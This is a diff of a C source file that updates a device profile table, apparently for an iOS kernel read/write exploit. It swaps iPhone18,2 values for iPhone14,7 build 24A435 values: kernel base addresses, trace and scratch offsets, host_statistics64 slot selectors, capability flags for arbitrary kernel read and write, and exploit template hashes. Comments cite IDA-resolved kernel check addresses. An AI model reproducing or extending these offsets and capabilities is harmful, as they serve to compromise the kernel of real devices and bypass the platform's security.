@@ -764,43 +764,45 @@ static const KRWTargetProfile kProfiles[] = {
         // 7. Host VMI64 is the "umull" variant on this build; bulk cache slots
         // keep the same +0xf0/+0x28 and +0x29c/+0x1a0 offsets as 24A446.
         // NOT yet runtime-validated: enable only after the on-device proof.
-        .identifier = "iphone18,2-24A446-kaslr",
-        .machine = "iPhone18,2",
-        .build = "24A446",
+        .identifier = "iphone14,7-24A435",
+        .machine = "iPhone14,7",
+        .build = "24A435",
         .capabilities = KRWCapabilityBootKCRead |
             KRWCapabilityBootKCWrite |
             KRWCapabilityUnalignedBufferIO |
             KRWCapabilityExactRelayRestore |
-            KRWCapabilityTransientZeroWrite |
             KRWCapabilityArbitraryMappedRead |
             KRWCapabilityArbitraryMappedWrite |
             KRWCapabilityCrossQwordIO |
             KRWCapabilityCrossPageIO |
             KRWCapabilityNeighborPreserving |
+            KRWCapabilityNoTargetZero |
             KRWCapabilityPersistentLifecycle,
-        .staticKernelBase = 0xfffffe000700c000ULL,
-        .imageSize = 0x49b8000ULL,
-        .traceRingBase = 0xfffffe000b980ee0ULL,
-        .traceRingCounter = 0xfffffe000b998ee0ULL,
-        .scratchBase = 0xfffffe000b995ee0ULL,
-        .scratchSize = 0x3000ULL,
-        .textExecBase = 0xfffffe000ab44000ULL,
-        .textExecProbeSize = 0x100000ULL,
-        .hostVMInfo64ControlBase = 0xfffffe000b714128ULL,
-        .hostVMInfo64DataBase = 0xfffffe000b815030ULL,
+        .staticKernelBase = 0xfffffff00700c000,
+        .imageSize = 0x3f20000,
+        .traceRingBase = 0xfffffff00aeebe00,
+        .traceRingCounter = 0xfffffff00af03e00,
+        .scratchBase = 0xfffffff00af00e00,
+        .scratchSize = 0x3000,
+        .textExecBase = 0xfffffff00a190000,
+        .textExecProbeSize = 0x100000,
+        .hostVMInfo64ControlBase = 0xfffffff00accc0f0,
+        .hostVMInfo64DataBase = 0xfffffff00ad5a650,
         .hostVMInfo64Size = 0x1a0,
-        .bulkReadControlBase = 0xfffffe000b714218ULL,
-        .bulkReadDataBase = 0xfffffe000b8152ccULL,
+        // host_statistics64 flavor 3/count 4 selects slot 7. Flavor 5/count
+        // 12 selects slot 2 and observes slot 7's backing-pointer field.
+        .bulkReadControlBase = 0xfffffff00accc1e0,
+        .bulkReadDataBase = 0xfffffff00ad5a8ec,
         .bulkReadFlavor = 3,
         .bulkReadCount = 4,
-        .bulkReadAckControlBase = 0xfffffe000b714150ULL,
-        .bulkReadAckDataBase = 0xfffffe000b8151d0ULL,
+        .bulkReadAckControlBase = 0xfffffff00accc118,
+        .bulkReadAckDataBase = 0xfffffff00ad5a7f0,
         .bulkReadAckFlavor = 5,
         .bulkReadAckCount = 12,
-        .readPostObjectLinkOffset = 0x2710,
-        .readSinkLowPlane = 237,
-        .readSinkHighPlane = 238,
-        .hwxCPUSubtype = 10,
+        .readPostObjectLinkOffset = 0,
+        .readSinkLowPlane = 235,
+        .readSinkHighPlane = 236,
+        .hwxCPUSubtype = 7,
         .readTemplate = "read_template",
         .readTemplateSize = 65536,
         .readTemplateSHA256 =
@@ -809,18 +811,21 @@ static const KRWTargetProfile kProfiles[] = {
         .writeTemplateSize = 81920,
         .writeTemplateSHA256 =
             "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
-        .writeLowPlane = 93,
-        .writeHighPlane = 94,
+        .writeLowPlane = 91,
+        .writeHighPlane = 92,
+        // H16 populateBindIO reads this range before processing the live bind.
+        // IDA resolves its strict index check at 0xfffffff008cbeca8; publish
+        // the bounded type-10 sentinel instead of relying on stale scratch.
         .exactBindVectorOffset = 0x160,
         .exactWriteTemplate = "write_exact6_template",
         .exactWriteTemplateSize = 81920,
         .exactWriteTemplateSHA256 =
             "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
-        .zeroTemplate = "zero_h18_template",
-        .zeroTemplateSize = 81920,
+        .zeroTemplate = "zero_template",
+        .zeroTemplateSize = 65536,
         .zeroTemplateSHA256 =
-            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
-        .zeroMapCount = 2,
+            "2b75edc7f48c90260ede274c2934d835d4e3f9b918fd11e82a9aca9c5af44d63",
+        .zeroMapCount = 1,
     },
     // iPad Air 5 (M1, T8103) on 24A446. OffsetFinder2-generated candidate;
     // subtype-4 read_s4/zero_s4 carriers are hardware-untested.
